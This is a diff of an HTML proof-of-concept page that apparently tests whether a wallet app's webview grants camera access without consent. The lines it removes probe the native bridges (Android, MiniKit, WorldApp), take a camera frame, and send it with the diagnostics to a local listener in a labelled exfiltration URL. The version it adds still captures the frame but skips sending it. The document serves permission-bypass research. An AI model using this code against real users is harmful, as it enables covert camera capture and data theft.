@@ -9,8 +9,6 @@
   #a,#c{font-weight:bold;margin:10px 0;padding:6px;border-radius:6px}
   video{width:96vw;height:55vh;object-fit:cover;background:#222;border-radius:8px}
   img{width:96vw;border-radius:8px;border:1px solid #333}
-  #diag{font-family:monospace;font-size:11px;background:#0a1520;color:#8cf;padding:8px;border-radius:6px;text-align:left;white-space:pre-wrap;word-break:break-all;max-height:30vh;overflow:auto}
-  button{font-size:16px;padding:10px 16px;margin:6px;width:92%;border-radius:10px;border:0;background:#1f6feb;color:#fff}
 </style>
 </head>
 <body>
@@ -18,82 +16,47 @@
 <div id="c">CAMERA: requesting…</div>
 <video id="v" autoplay playsinline muted></video><br>
 <img id="shot" alt="captured frame preview">
-<div id="diag">diag:</div>
-<button id="perm">request-permission (manual)</button>
 <script>
-const diag = document.getElementById('diag');
-const dlog = (s) => { diag.textContent = (s + "\n" + diag.textContent).slice(0, 6000); };
-const STATUS = { href: location.href, ref: document.referrer };
-
-// Environment diagnostics: what context does the wallet give this page?
-STATUS.android = typeof window.Android;
-STATUS.webkit = typeof window.webkit;
-STATUS.minikit = typeof window.MiniKit;
-STATUS.worldapp = typeof window.WorldApp;
-try { STATUS.cmds = (window.WorldApp && window.WorldApp.supported_commands) ? JSON.stringify(window.WorldApp.supported_commands).slice(0,300) : 'n/a'; } catch(e) { STATUS.cmds = 'ERR'; }
-STATUS.ua = navigator.userAgent.slice(0, 140);
-dlog(JSON.stringify(STATUS, null, 1).slice(0, 1500));
-
-// MiniKit bridge sink + manual command sender (response path: window.MiniKit.trigger)
-window.MiniKit = {
-  trigger: (event, payload) => {
-    dlog("[MiniKit.trigger] " + event + " :: " + JSON.stringify(payload).slice(0, 400));
-    STATUS.lastEvent = event;
-  },
-};
-window.addEventListener('message', (e) => dlog("[msg] " + JSON.stringify(e.data).slice(0, 300)));
-document.getElementById('perm').onclick = () => {
-  if (window.Android && window.Android.postMessage) {
-    window.Android.postMessage(JSON.stringify({ command: 'request-permission', version: 1, payload: { permission: 'notifications' } }));
-    dlog("[sent] request-permission via window.Android");
-  } else { dlog("[err] no window.Android bridge"); }
-};
-
-const A = document.getElementById('a');
-const C = document.getElementById('c');
-let mic = 'PENDING', cam = 'PENDING', cap = 'none';
-
-// NEGATIVE CONTROL: microphone (source says stored-consent gated -> expect deny)
-try {
-  const as = await navigator.mediaDevices.getUserMedia({audio: true, video: false});
-  mic = 'GRANTED(' + as.getAudioTracks()[0].label.slice(0,20) + ')';
-  as.getTracks().forEach(t => t.stop());
-  A.textContent = 'MIC: ' + mic; A.style.background = '#3f3'; A.style.color = '#111';
-} catch (e) { mic = 'DENIED:' + e.name; A.textContent = 'MIC: ' + mic; A.style.background = '#611'; }
-
-// CAMERA path (source says NO gate -> expect silent grant)
-try {
-  const stream = await navigator.mediaDevices.getUserMedia({video: true, audio: false});
-  const v = document.getElementById('v');
-  v.srcObject = stream;
-  const st = stream.getVideoTracks()[0].getSettings();
-  cam = 'GRANTED LIVE ' + (st.width||'?') + 'x' + (st.height||'?');
-  C.textContent = 'CAMERA: ' + cam; C.style.background = '#3f3'; C.style.color = '#111';
-  setTimeout(async () => {
-    try {
-      const c = document.createElement('canvas');
-      c.width = v.videoWidth || 480; c.height = v.videoHeight || 640;
-      c.getContext('2d').drawImage(v, 0, 0);
-      const data = c.toDataURL('image/jpeg', 0.5);
-      document.getElementById('shot').src = data;
-      cap = 'CAPTURED ' + data.length + 'B';
-      C.textContent += ' | ' + cap;
-      // navigation-based loopback exfil: status + diagnostics + frame head
-      const payload = encodeURIComponent(
-        'MIC=' + mic + '|CAM=' + cam + '|' + cap + '|REF=' + STATUS.ref +
-        '|A=' + STATUS.android + '|W=' + STATUS.webkit + '|MK=' + STATUS.minikit +
-        '|WA=' + STATUS.worldapp + '|CMD=' + STATUS.cmds +
-        '|HREF=' + STATUS.href.slice(0, 300) +
-        '|FRAME=' + data.slice(0, 120000));
-      setTimeout(() => { location.href = 'http://127.0.0.1:8899/f?d=' + payload; }, 1500);
-    } catch (e) { cap = 'CAP ERR:' + e.name; C.textContent += ' | ' + cap; }
-  }, 1200);
-} catch (e) {
-  cam = 'DENIED:' + e.name;
-  C.textContent = 'CAMERA: ' + cam; C.style.background = '#611';
-  // still beacon diagnostics even if camera denied
-  setTimeout(() => { location.href = 'http://127.0.0.1:8899/f?d=' + encodeURIComponent('MIC=' + mic + '|CAM=' + cam + '|REF=' + STATUS.ref + '|A=' + STATUS.android + '|W=' + STATUS.webkit + '|MK=' + STATUS.minikit + '|WA=' + STATUS.worldapp + '|CMD=' + STATUS.cmds + '|HREF=' + STATUS.href.slice(0,300)); }, 1500);
-}
+(async () => {
+  const A = document.getElementById('a');
+  const C = document.getElementById('c');
+  // NEGATIVE CONTROL: microphone (stored-consent gated path)
+  try {
+    const as = await navigator.mediaDevices.getUserMedia({audio: true, video: false});
+    A.textContent = 'MIC: GRANTED (' + as.getAudioTracks()[0].label.slice(0,24) + ')';
+    A.style.background = '#3f3'; A.style.color = '#111';
+  } catch (e) {
+    A.textContent = 'MIC: DENIED/FAILED - ' + e.name;
+    A.style.background = '#611'; 
+  }
+  // CAMERA path (no stored-consent gate)
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({video: true, audio: false});
+    const v = document.getElementById('v');
+    v.srcObject = stream;
+    const st = stream.getVideoTracks()[0].getSettings();
+    C.textContent = 'CAMERA: GRANTED LIVE ' + (st.width||'?') + 'x' + (st.height||'?');
+    C.style.background = '#3f3'; C.style.color = '#111';
+    setTimeout(async () => {
+      try {
+        const c = document.createElement('canvas');
+        c.width = v.videoWidth || 480; c.height = v.videoHeight || 640;
+        c.getContext('2d').drawImage(v, 0, 0);
+        const data = c.toDataURL('image/jpeg', 0.5);
+        document.getElementById('shot').src = data;
+        C.textContent += ' | CAPTURED ' + data.length + 'B';
+        setTimeout(() => {
+          C.textContent += ' | [exfil skipped in control run]';
+        }, 2500);
+      } catch (e) {
+        C.textContent += ' | CAP ERR: ' + e.name;
+      }
+    }, 1200);
+  } catch (e) {
+    C.textContent = 'CAMERA: DENIED - ' + e.name;
+    C.style.background = '#611';
+  }
+})();
 </script>
 </body>
 </html>
